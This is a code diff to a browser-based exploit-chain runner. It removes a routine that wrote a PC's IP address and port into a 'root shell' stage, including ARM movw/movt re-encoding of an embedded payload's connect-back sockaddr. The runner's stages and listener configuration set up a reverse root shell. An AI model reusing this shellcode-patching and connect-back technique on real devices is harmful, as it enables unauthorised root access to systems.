@@ -57,54 +57,9 @@
   }
 
   // ---------------------------------------------------------------- stages --
-  function validIp(s) {
-    var p = String(s || '').split('.');
-    if (p.length !== 4) return false;
-    for (var i = 0; i < 4; i++) {
-      if (!/^\d+$/.test(p[i]) || +p[i] > 255) return false;
-    }
-    return true;
-  }
 
-  // ARM movw/movt encoding for a 16-bit immediate.
-  function armMov(imm16, isMovt) {
-    var base = isMovt ? 0xE3400000 : 0xE3000000;
-    return (base | ((imm16 >>> 12) << 16) | (imm16 & 0xfff)) >>> 0;
-  }
-
-  function patchRootSource(src) {
-    if (!validIp(cfg.pcIp) && /^\d+\.\d+\.\d+\.\d+$/.test(location.hostname)) {
-      cfg.pcIp = location.hostname; // page loaded by IP: use it
-    }
-    if (!validIp(cfg.pcIp)) {
-      log('X PC IP unknown - set pcIp in config.jsonc', 'err');
-      return src;
-    }
-    var ip = String(cfg.pcIp).split('.');
-    var port = cfg.listeners.drop.port & 0xffff;
-    // sockaddr_in stores the port in network byte order
-    var portNet = (((port >> 8) & 0xff) | ((port & 0xff) << 8)) & 0xffff;
-    var ipNum = ((parseInt(ip[0], 10) | (parseInt(ip[1], 10) << 8) |
-                (parseInt(ip[2], 10) << 16) | (parseInt(ip[3], 10) << 24))) >>> 0;
-    var w0 = (2 | (portNet << 16)) >>> 0;
-
-    // 1. the stub's own fallback sockaddr
-    src = src.replace(/wr64\(SOCK2, 0x[0-9a-fA-F]+, 0x[0-9a-fA-F]+\);/,
-      'wr64(SOCK2, 0x' + hex(w0) + ', 0x' + hex(ipNum) + ');');
-
-    // 2. the embedded drop payload builds its own sockaddr with movw/movt:
-    //    movw ip.lo / movt ip.hi / movt port
-    var known = {
-      '0xe300000a': armMov(ipNum & 0xffff, false),
-      '0xe3400100': armMov((ipNum >>> 16) & 0xffff, true),
-      '0xe3470211': armMov(portNet, true)
-    };
-    src = src.replace(/0x[0-9a-fA-F]{8}/g, function (t) {
-      var v = known[t.toLowerCase()];
-      return v === undefined ? t : '0x' + hex(v);
-    });
-    return src;
-  }
+  // root.js resolves its connect-back IP/port itself from /__config, so it
+  // needs no source patching here (and neither does any other runner).
 
   function runStage(label, url, patch, cb) {
     log('> ' + label, 'stage');
@@ -148,7 +103,7 @@
       (cfg.listeners.externalTerm.enabled
         ? 'enabled on :' + cfg.listeners.externalTerm.port
         : 'disabled (config)'), 'dim');
-    runStage('root shell', cfg.exploit.root, patchRootSource, function () {});
+    runStage('root shell', cfg.exploit.root, null, function () {});
   }
 
   function runAll() {
